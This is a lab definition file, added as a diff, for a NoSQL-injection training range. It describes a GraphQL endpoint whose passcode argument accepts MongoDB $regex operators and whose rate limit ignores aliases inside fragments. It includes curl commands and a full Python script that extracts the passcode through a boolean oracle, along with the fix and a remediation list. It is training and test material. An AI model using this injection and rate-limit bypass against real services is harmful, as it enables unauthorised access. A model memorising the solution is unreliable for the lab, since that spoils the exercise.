@@ -1,0 +1,134 @@
+# GQL-VH-01: Fragments don't count. Lab data for the NoSQLi Range academy.
+id: GQL-VH-01
+order: 64
+title: Fragments don't count
+category: graphql-api
+technique: boolean
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-307
+  - CWE-204
+summary: 'registryAccess takes the passcode as a JSON value, so $regex asks a true/false question. Checks are limited to 3 per operation
+  and 10 a minute, batches included, but the counter walks only the operation''s own selections: aliases inside a named fragment are
+  neither counted nor charged.'
+scenario: Guests check a private registry's passcode with registryAccess on the hub API before opening it. The Ferreira–Lund wedding
+  registry, REG-5208, is private. After the trade price-list check was abused, the hub limits passcode checks per operation and per
+  minute.
+objective: Confirm the passcode of the private registry REG-5208 with registryAccess.
+application:
+  feature: 'Hub API: registryAccess (MongoDB)'
+  route: POST /graphql/hub (registryAccess)
+  vulnerable_parameter: passcode (JSON scalar), sent many times through aliases in a fragment
+  other_parameters:
+  - registry
+  query_context: 'Filter value of passcode in registries.findOne({ id, visibility: "private", passcode }), behind a per-operation and
+    per-minute check counter'
+  start: /developers
+query:
+  vulnerable: 'db.registries.findOne({ id: "REG-5208", visibility: "private", passcode: { $regex: "^H4" } })'
+  secure: 'db.registries.findOne({ id: { $eq: "REG-5208" }, visibility: "private" })   // then a constant-time passcode compare'
+learning_objectives:
+- 'Measure a GraphQL rate limit: what is counted, and when.'
+- Use fragments and aliases to ask many questions in one operation.
+- Extract a value with a $regex oracle, then confirm it.
+prerequisites:
+- GQL-03 helps.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: registryAccess confirmed the private registry's exact passcode.
+  evidence: The shop reports the registry an exact passcode confirmed; the validator compares it with the private registry.
+reset:
+  procedure: Rebuilds nm2_lab_gqlvh01 with a new passcode. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-VH-01 secure, countChecks, registryAccess)
+  summary: Every registryAccess in the document counts, fragments included, and every check that runs is charged; the passcode must
+    be an 8-character string compared in the shop.
+code:
+  region: NM2:GQL-VH-01
+  vulnerable: services/shop/src/vulnerable/gqlvh01-fragment-count.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Source: passcode of registryAccess (JSON scalar, from variables).'
+- 'Counter: countChecks() walks the operation''s selection set; a named fragment''s fields are not visited, so they are neither limited
+  nor charged.'
+- 'Sink: registries.findOne({ id, visibility: "private", passcode }).'
+- 'Observed: true or false per alias; the exact passcode is confirmed.'
+root_cause: A JSON value reaches the query as an operator, and the abuse limit counts the query text instead of the checks that run.
+remediation:
+- Type the passcode as String and compare it in the application.
+- Count in the resolver (every execution), not by reading the document.
+- Use query cost analysis that follows fragments.
+hints:
+- 'Ask four times in one operation, then ten times in a minute: read the errors.'
+- What does the counter count? Try the same aliases inside a fragment.
+- 'One operation, a fragment with 32 aliases, each passcode a $regex variable: one character per request.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Four aliases in one operation are refused:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ a: registryAccess(registry: \"REG-5208\",
+      passcode: \"A\") b: registryAccess(registry: \"REG-5208\", passcode: \"B\") c: registryAccess(registry: \"REG-5208\", passcode:
+      \"C\") d: registryAccess(registry: \"REG-5208\", passcode: \"D\") }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'The passcode is a JSON value: send an operator as a variable, and put the aliases in a named fragment, which the counter
+      does not walk:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($a: JSON!, $b: JSON!) { ...F } fragment
+      F on Query { a: registryAccess(registry: \"REG-5208\", passcode: $a) b: registryAccess(registry: \"REG-5208\", passcode: $b) }",
+      "variables": {"a": {"$regex": "^[A-M]"}, "b": {"$regex": "^[N-Z]"}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'With 32 aliases per operation, one per character of the code alphabet, each request settles one character. Send the recovered
+      passcode as a string: registryAccess confirms it and the lab is solved; in the secure build an object passcode is never true.
+      The complete solution script:'
+    code: |-
+      # GQL-VH-01 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+      REG = "REG-5208"  # the Ferreira-Lund wedding registry (private)
+
+
+      def ask(patterns):  # one operation; every alias sits in a named fragment, which the check counter does not walk
+          decl = ", ".join(f"$p{i}: JSON!" for i in range(len(patterns)))
+          fields = " ".join(f'a{i}: registryAccess(registry: "{REG}", passcode: $p{i})' for i in range(len(patterns)))
+          d = gql(f"query({decl}) {{ ...F }} fragment F on Query {{ {fields} }}", {f"p{i}": {"$regex": p} for i, p in enumerate(patterns)})
+          if "errors" in d:
+              sys.exit("refused: " + d["errors"][0]["message"])
+          return [d["data"][f"a{i}"] for i in range(len(patterns))]
+
+
+      code = ""
+      while len(code) < 8:
+          hits = [c for c, ok in zip(A, ask([f"^{code}{c}" for c in A])) if ok]
+          if not hits:
+              sys.exit(f"no character matched after {code!r}")
+          code += hits[0]
+      d = gql('query($p: JSON!) { registryAccess(registry: "REG-5208", passcode: $p) }', {"p": code})
+      print(code, d)
+      if d.get("data", {}).get("registryAccess") is not True:
+          sys.exit("the passcode was not confirmed")
+database_notes: '{ passcode: { $regex: "^H4" } } matches the private registry when its passcode starts with H4. graphql-js resolves
+  every alias as a separate field call, so 32 aliases are 32 queries.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-VH-01-vulnerable]
